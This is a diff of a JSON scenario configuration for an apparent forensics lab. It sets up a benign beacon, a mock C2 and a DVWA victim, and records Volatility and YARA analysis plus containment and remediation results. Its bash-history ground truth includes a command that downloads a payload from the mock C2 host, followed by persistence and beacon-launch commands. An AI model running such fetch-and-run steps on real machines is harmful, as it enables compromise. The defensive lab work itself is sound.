@@ -1,15 +1,15 @@
 {
   "scenario": "twin-controlled-v1",
-  "label": "controlled scenario \u2014 benign beacon, mock C2, never real malware",
+  "label": "controlled scenario — benign beacon, mock C2, never real malware",
   "safety": {
-    "malware": "none \u2014 benign beacon only (scenario/beacon/beacon.c)",
+    "malware": "none — benign beacon only (scenario/beacon/beacon.c)",
     "c2": "mock listener you run yourself (scenario/mock_c2/mock_c2.py)",
     "network": "isolated lab network; no public ports; never run against third parties",
     "dumps": "memory dumps stay off the pool, are never committed, and are encrypted at rest"
   },
   "victim": {
     "image": "vulnerables/web-dvwa@sha256:dae203fe11646a86937bf04db0079adef295f426da68a92b40e3b181f337daa7",
-    "app": "DVWA (Damn Vulnerable Web Application) \u2014 deliberately vulnerable OSS app, pinned by digest",
+    "app": "DVWA (Damn Vulnerable Web Application) — deliberately vulnerable OSS app, pinned by digest",
     "swap_note": "scenario/vuln_app/README.md names OWASP Juice Shop first; the pinned Juice Shop image (bkimminich/juice-shop@sha256:c8288fd89be5f223479806211603c3de10c62fc650bba101772f2aef5abeef0d) is shell-less (no /bin/sh) and cannot host the benign harness or in-memory bash-history ground truth, so the documented fallback to DVWA was taken and is recorded here (do not claim Juice Shop for this run).",
     "resources": "2 vCPU / 2 GiB / boot-only OCI machine",
     "service_port": 80
@@ -30,7 +30,7 @@
   },
   "expected": {
     "volatility": {
-      "banners": "Linux version 6.18.66 (virtax@virtax) \u2014 must match the rebuilt ISF",
+      "banners": "Linux version 6.18.66 (virtax@virtax) — must match the rebuilt ISF",
       "linux.pslist": [
         "beacon process (/opt/beacon/beacon) present (pslist COMM beacon / psaux cmdline)",
         "victim app server processes present (apache2 + mysqld)"
@@ -44,7 +44,7 @@
         "TCP SYN_SENT connection attempt from beacon pid toward <c2>:4444"
       ],
       "linux.malfind": [
-        "no injected code expected \u2014 the scenario uses a userland process, not shellcode; record the empty result honestly"
+        "no injected code expected — the scenario uses a userland process, not shellcode; record the empty result honestly"
       ]
     },
     "yara": {
@@ -58,7 +58,7 @@
     "replay": {
       "R1_isolated_twin": "on the fresh twin network with --egress eth0=none; mock C2 is on another network; attempts fail (timeout)",
       "R2_control_twin": "on the replay-open network with the mock C2 and --egress eth0=all; attempts answered (ACK logged)",
-      "R1b_same_network_probe": "on the replay-open network with --egress eth0=none; attempts STILL answered \u2014 egress rules are outbound-internet only and do not separate machines on the same network",
+      "R1b_same_network_probe": "on the replay-open network with --egress eth0=none; attempts STILL answered — egress rules are outbound-internet only and do not separate machines on the same network",
       "conntrack": "inherited entries flushed (`conntrack -D -p tcp --state SYN_SENT`) or waited out (>= 2 min)"
     },
     "containment": {
@@ -77,9 +77,256 @@
     }
   },
   "todo_evidence": [
-    "replay differential counts over N>=20 runs",
-    "containment check outputs and original-untouched proof over N>=20 runs",
-    "remediation probe outputs over N>=20 runs",
-    "N>=100 capture/fork trials and N>=20 acquisition/analysis runs"
-  ]
+    "N>=100 capture/fork trials (median/p95/worst, steal stated) — evidence program (HOME-129)",
+    "N>=20 acquisition/analysis runs — evidence program (HOME-129)",
+    "replay N>=20, containment N>=20, remediation N>=20 — MEASURED in HOME-128 (results/boxd/replay.csv, containment.csv, remediation.csv); real Rust twin replay/contain/remediate re-run in HOME-130",
+    "failure injection >=1 — evidence program (HOME-129)"
+  ],
+  "profiles": {
+    "dvwa-beacon": {
+      "scenario": "twin-controlled-v1-efi",
+      "label": "controlled scenario on EFI Debian 13 victim — benign beacon, mock C2, DVWA, never real malware",
+      "folded_from": "results/boxd/p1-scenario.json (HOME-128 / HOME-325, measured on twin-b 2026-12-29; EFI Debian 13 path)",
+      "host": {
+        "boxd_machine": "twin-b",
+        "boxd_machine_id": "863009f0-f8d4-4f45-ba05-19f266905900",
+        "size": "16 vCPU / 32 GiB",
+        "region": "fra",
+        "virtax": "0.1.26",
+        "cluster_build": "8879778c328afbbf"
+      },
+      "victim": {
+        "machine_id": "mch_f404295b76f6d2215913",
+        "name": "p1-victim",
+        "ip": "10.64.0.3",
+        "kind": "efi",
+        "cpus": 2,
+        "memory_bytes": 2147483648,
+        "image": "Debian 13 (trixie) genericcloud amd64, customized by scripts/build-efi-image.sh (GRUB no5lvl, AVML 0.21.0, twin-collector, 10-all-ether.network)",
+        "image_sha256": "7da0709bf85bcf1580827113fc3b44cceb298dc6e27dfd02d9349633e366b6f5",
+        "kernel": "6.12.122+deb13-cloud-amd64 #1 SMP PREEMPT_DYNAMIC Debian 6.12.122-1 2026-12-15",
+        "cmdline_has_no5lvl": true,
+        "network": "p1-open",
+        "network_id": "net_681aab417ff113c5fbe3",
+        "egress_initial": "all",
+        "egress_final": "none (containment stage)",
+        "guest_user": "twin",
+        "ssh_key_default": "~/.ssh/twin_efi"
+      },
+      "vuln_app": {
+        "app": "DVWA 2.5 (digininja/DVWA) — deliberately vulnerable OSS web app",
+        "swap_from": "OWASP Juice Shop (scenario/vuln_app/README.md documented fallback; the EFI Debian guest has no container runtime and 2 GiB RAM)",
+        "source_tarball": "https://github.com/digininja/DVWA/archive/refs/tags/2.5.tar.gz",
+        "source_sha256": "83a79f2ecb805117ef04f946d1e8b96332307073a3fa46d321ad07cc9a840b09",
+        "source_size_bytes": 857252,
+        "stack": "Apache 2.4.72 + PHP 8.4.29 + MariaDB 11.8.10",
+        "service_port": 8080,
+        "health_url": "http://127.0.0.1:8080/login.php",
+        "health_title": "Login :: Damn Vulnerable Web Application (DVWA)",
+        "db_credential_note": "lab-only credential set inside the disposable guest; not committed"
+      },
+      "beacon": {
+        "path": "/opt/beacon/beacon",
+        "sha256": "ee17247ab5777b52bf10b442805322c0bddcbde1134fa88487dd6e2f5136a2d3",
+        "size_bytes": 1057256,
+        "build": "gcc 13.3.0 -O2 -Wall -Wextra -Werror -static from scenario/beacon/beacon.c (static x86-64 ELF)",
+        "marker": "TWIN_BENIGN_BEACON_MARKER_7f3a9c",
+        "protocol": "TWIN-BENIGN-BEACON v1",
+        "running_process": "pid 13859 /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 2 --log /var/log/twin-beacon.log (started 2026-12-29T21:52:33Z)",
+        "history_attempt_process": "pid 13842 --attempts 3 (from interactive bash history)",
+        "log": "/var/log/twin-beacon.log",
+        "process": "beacon",
+        "pid_recorded": 13859
+      },
+      "persistence": {
+        "path": "/etc/cron.d/twin-beacon",
+        "sha256": "c5cc2d3cb172970dbc847606a29b01c338b5decfc0110287a3a35f1d8f6b8d49",
+        "note": "benign cron fixture installed; cron daemon not running (artifact only, avoids extra beacon spawns)"
+      },
+      "bash_history_ground_truth": [
+        "wget -qO /tmp/beacon http://10.64.0.2:4444/beacon",
+        "bash /tmp/persistence.sh",
+        "/opt/beacon/beacon --host 10.64.0.2 --port 4444 --attempts 3 --log /var/log/twin-beacon.log",
+        "cat /etc/cron.d/twin-beacon"
+      ],
+      "mock_c2": {
+        "machine_id": "mch_ec47b5e04e5279dc9c08",
+        "name": "p1-c2",
+        "ip": "10.64.0.2",
+        "port": 4444,
+        "script": "scenario/mock_c2/mock_c2.py",
+        "sha256": "1c2260bb8020e2895b9262b3a28682a375b01eb9c82100018c8a88e235d53443",
+        "reply": "ACK TWIN-BENIGN-C2",
+        "log": "/var/log/mock_c2.jsonl",
+        "network": "p1-open",
+        "egress": "none"
+      },
+      "yara": {
+        "rule_file": "scenario/rules/twin_beacon.yar",
+        "sha256": "6dabc219073c0700bed9101842d227d7eee4120579e4a6a5b5c7246b695264bb",
+        "rule": "Twin_Benign_Beacon_Strings",
+        "strings": [
+          "TWIN_BENIGN_BEACON_MARKER_7f3a9c",
+          "TWIN-BENIGN-BEACON v1"
+        ],
+        "repo_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+        "sha256_note": "P1 run on twin-b used the twin-b copy of scenario/rules/twin_beacon.yar (sha256 6dabc219..., metadata beacon_sha256 2230c997...); the repo copy is sha256 76aa63d9... (same rule name and strings, metadata beacon_sha256 aefdf83c... from the P0 beacon). twin incident records the actual rules sha256 it used and matches either recorded hash."
+      },
+      "acquisition": {
+        "tool": "AVML",
+        "version": "0.21.0",
+        "sha256": "e75597dcdcaaa8475fdc61643effb050f72aaa9cff677c7271386a9781bf4460",
+        "source": "/proc/kcore"
+      },
+      "analysis": {
+        "analyst": "twin-b boxd host (not a separate analyst machine)",
+        "volatility": "2.28.2 (stock, venv ~/tf5/venv)",
+        "isf": "6.12.122+deb13-cloud-amd64.json",
+        "isf_sha256": "a4c9265a256f2c3b2da6f3b443ecd408c66d4146b0642c3c65315ca6a64054e7",
+        "yara": "yara 4.5.0 CLI",
+        "expect_banner": "Linux version 6.12.122+deb13-cloud-amd64",
+        "pslist_expect": [
+          "beacon",
+          "apache2",
+          "mariadbd"
+        ],
+        "malfind_expected": "empty",
+        "min_pslist_rows": 10,
+        "analyst_note": "Vol3/YARA ran on the twin-b host (not a separate isolated analyst OCI machine) — recorded honestly"
+      },
+      "provenance_markers": {
+        "victim": "p1-victim-9c3f1a",
+        "c2": "p1-c2-4b7e2d",
+        "method": "systemd-run --setenv into /bin/sleep 100000; counted in memory dump (victim marker present, C2 marker absent)"
+      },
+      "topology_note": "p1-victim and p1-c2 share network p1-open; replay R1 is on a fresh isolated network per run (egress none), R2/R1b are forked onto p1-open (mock C2 same network; R2 egress all, R1b egress none). This deviates from the docs' separate victim-app network so the captured beacon has one fixed C2 IP reachable from both the original and R2/R1b; recorded honestly.",
+      "replay": {
+        "isolated_network_prefix": "twin-iso",
+        "control_network": "p1-open",
+        "control_egress": "eth0=all",
+        "window_seconds": 10,
+        "branches": {
+          "r1": {
+            "network": "fresh isolated network per run",
+            "egress": "eth0=none"
+          },
+          "r2": {
+            "network": "p1-open (mock C2 on the same network)",
+            "egress": "eth0=all"
+          },
+          "r1b": {
+            "network": "p1-open (mock C2 on the same network)",
+            "egress": "eth0=none"
+          }
+        },
+        "conntrack": "flush (sudo -n conntrack -F per run; host nf_conntrack does not show guest->guest 10.64.0.x traffic on this cluster — belt-and-braces)",
+        "p1_measured": {
+          "runs": 20,
+          "differential": "20/20",
+          "r1_total_attempts": 60,
+          "r1_total_answered": 0,
+          "r2_total_attempts": 123,
+          "r2_total_answered": 129,
+          "r1b_total_attempts": 122,
+          "r1b_total_answered": 126,
+          "capture_pause_ms": {
+            "median": 9,
+            "p95": 13,
+            "range": [
+              6,
+              13
+            ]
+          },
+          "point_ready_ms": {
+            "median": 40.5,
+            "p95": 83,
+            "range": [
+              22,
+              83
+            ]
+          },
+          "fork_create_ms_range": [
+            114,
+            258
+          ]
+        }
+      },
+      "containment": {
+        "net": "eth0",
+        "external_url": "http://1.1.1.1/",
+        "dns_name": "example.com",
+        "local_health_url": "http://127.0.0.1:8080/login.php",
+        "beacon_process": "beacon",
+        "scope": "vx machine egress <machine> eth0 --none cuts outbound internet only (per net device); it does NOT isolate the machine from same-network peers — use a separate network or unplug/network move for lateral isolation",
+        "p1_measured": {
+          "runs": 20,
+          "pass": "20/20",
+          "flip_ms_range": [
+            6,
+            10
+          ],
+          "curl_internet": "blocked_timeout 20/20",
+          "dns": "nxdomain 20/20 (resolvectl flush-caches + getent hosts example.com)",
+          "http_health": "200 20/20",
+          "same_network_peer_reachable": "20/20 (victim->C2:4444 ok and C2->victim:8080 200)",
+          "original_still_running": "20/20 (beacon pid 13859)",
+          "c2_hits_during_per_6s_trial": "4-5",
+          "restore_all": "20/20"
+        }
+      },
+      "remediation": {
+        "patch_description": "zero file blocks of /opt/beacon/beacon, /tmp/beacon, /var/log/twin-beacon.log, /tmp/persistence.sh; stop beacon; zero free memory (MemAvailable - 160 MiB); remove the files + /etc/cron.d/twin-beacon; drop_caches",
+        "patch_script": "timeout 5 systemctl stop twin-beacon-loop.service 2>/dev/null || true\npkill -9 -x beacon 2>/dev/null || true\nsleep 1\npython3 - <<'PY'\nimport os\nfor f in [\"/opt/beacon/beacon\", \"/tmp/beacon\", \"/var/log/twin-beacon.log\", \"/tmp/persistence.sh\"]:\n    try:\n        sz = os.path.getsize(f)\n        with open(f, \"r+b\") as fh:\n            fh.write(b\"\\0\" * sz)\n            fh.flush()\n            os.fsync(fh.fileno())\n    except OSError:\n        pass\ntry:\n    target = 0\n    for line in open(\"/proc/meminfo\"):\n        if line.startswith(\"MemAvailable:\"):\n            target = max(0, int(line.split()[1]) * 1024 - 160 * 1024 * 1024)\n    chunks = []\n    got = 0\n    while got < target:\n        n = min(32 * 1024 * 1024, target - got)\n        try:\n            b = bytearray(n)\n            for i in range(0, n, 4096):\n                b[i] = 0\n            chunks.append(b)\n            got += n\n        except MemoryError:\n            break\n    print(\"zeroed_bytes=%d\" % got)\n    del chunks\nexcept Exception as e:\n    print(\"scrub_error=%s\" % e)\nPY\nrm -f /opt/beacon/beacon /etc/cron.d/twin-beacon /tmp/beacon /tmp/persistence.sh /var/log/twin-beacon.log\nrmdir /opt/beacon 2>/dev/null || true\nsync\necho 3 > /proc/sys/vm/drop_caches 2>/dev/null || true\nsync\necho \"after_patch_beacon=$(pgrep -x beacon | tr '\\n' ',' || true)\"\necho \"after_patch_bin=$([ -f /opt/beacon/beacon ] && echo yes || echo no)\"\necho \"after_patch_cron=$([ -f /etc/cron.d/twin-beacon ] && echo yes || echo no)\"\ncurl -s -m 3 -o /dev/null -w 'after_patch_app=%{http_code}\\n' http://127.0.0.1:8080/login.php || true",
+        "probe_script": "b=$(pgrep -x beacon | head -1); f=no; [ -f /opt/beacon/beacon ] && f=yes; c=no; [ -f /etc/cron.d/twin-beacon ] && c=yes; app=$(curl -s -m 3 -o /dev/null -w \"%{http_code}\" http://127.0.0.1:8080/login.php 2>/dev/null || echo 000); echo \"pid=${b:-none} bin=$f cron=$c app=$app\"",
+        "patched_expect": [
+          "pid=none",
+          "bin=no",
+          "cron=no",
+          "app=200"
+        ],
+        "unpatched_expect": [
+          "bin=yes",
+          "cron=yes",
+          "app=200"
+        ],
+        "patched_label": "beacon_absent_app_200",
+        "unpatched_label": "beacon_present_app_200",
+        "beacon_process": "beacon",
+        "beacon_path": "/opt/beacon/beacon",
+        "cron_path": "/etc/cron.d/twin-beacon",
+        "yara_proof_enabled": true,
+        "yara_proof_note": "YARA hits on patched memory are recorded as measured, not as a pass gate: the patch removes the beacon process, files and log and scrubs free memory, but freed-page/slab copies of the beacon protocol line can survive a warm reboot (P1 reboot N=1: 0 hits; incident runs: 0-1 rule hit / 1-2 string offsets after reboot). Remediation passes on the probe differential (process/files gone, app 200), original untouched, rollback, and pslist beacon 0.",
+        "p1_measured": {
+          "runs": 20,
+          "probe_differential_ok": "20/20",
+          "original_untouched": "20/20",
+          "rollback_ok": "20/20",
+          "patch_diff_sha256": "f3a297415cf0cc5dbc7e393f29548088b404cf4f9ec4fc44a9563fcfe2ab9d4d",
+          "yara_pre_fix_rule_hits": 1,
+          "yara_patched_in_memory_rule_hits": 1,
+          "yara_patched_in_memory_string_offsets": 4,
+          "yara_after_reboot_rule_hits": 0,
+          "reboot_ms": 16061
+        }
+      },
+      "p1_measured": {
+        "report": "HOME-128 (HOME-325), twin-b 2026-12-29",
+        "replay": "20/20 differential",
+        "containment": "20/20 pass",
+        "remediation": "20/20 differential, 20/20 original untouched, 20/20 rollback",
+        "capture_pause_ms_median": 9,
+        "point_ready_ms_median": 40.5,
+        "fork_create_ms_range": [
+          114,
+          258
+        ],
+        "yara_clean": "only after reboot of the remediated twin (in-memory patched dump keeps 1 rule hit / 4 residual offsets)",
+        "sockstat_caveat": "sockstat had 0 TCP rows in two natural dumps; SIGSTOP-freezing the beacon mid-SYN_SENT recovered the ground-truth row (beacon 13859 -> 10.64.0.2:4444 SYN_SENT)",
+        "analyst_placement_caveat": "Vol3/YARA ran on the twin-b host, not a separate isolated analyst OCI machine",
+        "efi_control_channel": "EFI machines have no virtax guest channel; the twin CLI uses direct host->guest SSH (sudo bash -s) on the lab address for EFI, vx machine exec for OCI",
+        "topology_caveat": "victim and mock C2 share p1-open; R1 is on a fresh isolated network per run"
+      }
+    }
+  },
+  "profiles_note": "twin incident --scenario dvwa-beacon reads profiles['dvwa-beacon'] (EFI Debian 13 scenario, values folded from results/boxd/p1-scenario.json and the 2026-12-29 P1 run on twin-b). Top-level fields describe the OCI P0 scenario."
 }
